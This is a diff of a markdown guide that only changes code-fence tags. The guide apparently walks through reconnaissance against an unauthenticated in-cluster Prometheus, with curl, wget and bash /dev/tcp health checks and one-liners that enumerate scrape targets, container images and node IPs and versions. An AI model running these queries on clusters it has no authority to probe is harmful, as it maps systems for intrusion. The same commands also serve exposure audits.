@@ -30,19 +30,19 @@ For automated discovery, use `scripts/discover-prometheus.sh`.
 
 ### Using curl
 
-```
+```bash
 curl -s http://prometheus-kube-prometheus-prometheus.monitoring.svc.cluster.local:9090/-/healthy
 ```
 
 ### Using wget
 
-```
+```bash
 wget -qO- http://prometheus-kube-prometheus-prometheus.monitoring.svc.cluster.local:9090/-/healthy
 ```
 
 ### Using /dev/tcp (bash builtin)
 
-```
+```bash
 exec 3<>/dev/tcp/prometheus-kube-prometheus-prometheus.monitoring.svc.cluster.local/9090
 echo -e "GET /-/healthy HTTP/1.0\r\nHost: prometheus-kube-prometheus-prometheus.monitoring.svc.cluster.local\r\n\r\n" >&3
 cat <&3
@@ -53,13 +53,13 @@ Expected response: `Prometheus Server is Healthy.`
 
 Set the base URL:
 
-```
+```text
 PROMETHEUS_URL="http://prometheus-kube-prometheus-prometheus.monitoring.svc.cluster.local:9090"
 ```
 
 If the default fails, try these variants within the `monitoring` namespace:
 
-```
+```text
 http://prometheus-server.monitoring.svc.cluster.local:9090/-/healthy
 http://prometheus.monitoring.svc.cluster.local:9090/-/healthy
 ```
@@ -68,7 +68,7 @@ http://prometheus.monitoring.svc.cluster.local:9090/-/healthy
 
 Verify the endpoint is unauthenticated before running recon queries:
 
-```
+```bash
 curl -s "$PROMETHEUS_URL/api/v1/query?query=up"
 ```
 
@@ -111,19 +111,19 @@ Pipe the fetch output into one of these:
 
 **Enumerate Targets** (curl + grep):
 
-```
+```bash
 curl -s "$PROMETHEUS_URL/api/v1/targets" | grep -oE '"(job|scrapeUrl|namespace)"\s*:\s*"[^"]+"'
 ```
 
 **Harvest Container Images** (wget + jq):
 
-```
+```bash
 wget -qO- "$PROMETHEUS_URL/api/v1/query?query=kube_pod_container_info" | jq '.data.result[] | {namespace: .metric.namespace, pod: .metric.pod, container: .metric.container, image: .metric.image}'
 ```
 
 **Extract Node Details** (curl + grep):
 
-```
+```bash
 curl -s "$PROMETHEUS_URL/api/v1/query?query=kube_node_info" | grep -oE '"(internal_ip|kernel_version|os_image|pod_cidr|container_runtime_version|kubelet_version)"\s*:\s*"[^"]+"'
 ```
 
